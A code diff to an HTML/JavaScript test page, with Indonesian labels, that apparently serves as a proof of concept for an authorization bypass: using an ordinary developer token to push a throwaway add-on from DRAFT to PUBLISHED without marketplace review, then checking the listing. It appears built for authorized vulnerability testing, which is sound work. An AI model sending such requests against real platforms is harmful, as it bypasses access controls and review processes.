@@ -42,9 +42,20 @@ Prasyarat Y2: owner sudah uninstall add-on dari workspace dan accountId/amount/c
 <input id="currency" type="text" autocomplete="off" spellcheck="false" placeholder="mis. USD">
 <label for="visibility">visibility</label>
 <input id="visibility" type="text" autocomplete="off" spellcheck="false" value="PRIVATE">
+<label for="throwawayId">Throwaway PUBLIC add-on ID (yl-throwaway-check, Draft)</label>
+<input id="throwawayId" type="text" autocomplete="off" spellcheck="false" value="0b5f0e9f-5791-41ca-8467-63075877afb6">
+<label for="versionId">versionId throwaway (terisi dari U1)</label>
+<input id="versionId" type="text" autocomplete="off" spellcheck="false">
 
 <div>
 <button id="btnSub">0. Baca sub token (lokal, tanpa request)</button>
+</div>
+
+<h2>U — publish bypass throwaway PUBLIC Draft (token developer biasa, penentu Critical)</h2>
+<div>
+<button id="btnU1">U1. GET versions throwaway (ambil versionId + status awal)</button>
+<button id="btnU2" class="warn">U2. PUT status DRAFT-&gt;PUBLISHED (satu request penentu)</button>
+<button id="btnU3">U3. GET version + listing marketplace (verifikasi)</button>
 </div>
 
 <h2>Y3 — admin read-only (token developer biasa)</h2>
@@ -115,6 +126,35 @@ document.getElementById("btnSub").onclick = () => {
       log("userId terisi dari sub.");
     }
   } catch (e) { log("0 sub -> gagal decode: " + e.message); }
+};
+
+document.getElementById("btnU1").onclick = async () => {
+  const r = await call("U1 versions", "GET",
+    "/addons/" + encodeURIComponent(val("throwawayId")) + "/versions?page=0&pageSize=20");
+  if (r && r.status === 200) {
+    try {
+      const j = JSON.parse(r.text);
+      const items = j.data || j.items || j.content || j;
+      const v = (Array.isArray(items) ? items : []).find(x => x.versionNumber === "1.0.0") || (Array.isArray(items) ? items[0] : null);
+      if (v && v.id) {
+        document.getElementById("versionId").value = v.id;
+        log("U1 versionId terisi, status awal=" + (v.status || "?") + ". Lanjut U2 hanya bila status DRAFT.");
+      } else log("U1: versionId tidak ketemu di response, isi manual dari output.");
+    } catch (e) { log("U1 parse gagal: " + e.message); }
+  }
+};
+document.getElementById("btnU2").onclick = async () => {
+  if (!val("versionId")) { log("U2 -> versionId kosong, jalankan U1 dulu."); return; }
+  const r = await call("U2 publish", "PUT",
+    "/addons/" + encodeURIComponent(val("throwawayId")) + "/versions/" +
+    encodeURIComponent(val("versionId")) + "/status",
+    {feedback: "", newStatus: "PUBLISHED"});
+  log("U2 selesai. Apa pun hasilnya jalankan U3. 2xx + status PUBLISHED di U3 = review bypass Critical, STOP.");
+};
+document.getElementById("btnU3").onclick = async () => {
+  if (val("versionId")) await call("U3 version", "GET",
+    "/addons/" + encodeURIComponent(val("throwawayId")) + "/versions/" + encodeURIComponent(val("versionId")));
+  await call("U3 listing", "GET", "/marketplace/addons/" + encodeURIComponent(val("throwawayId")));
 };
 
 const Y3_LISTS = [
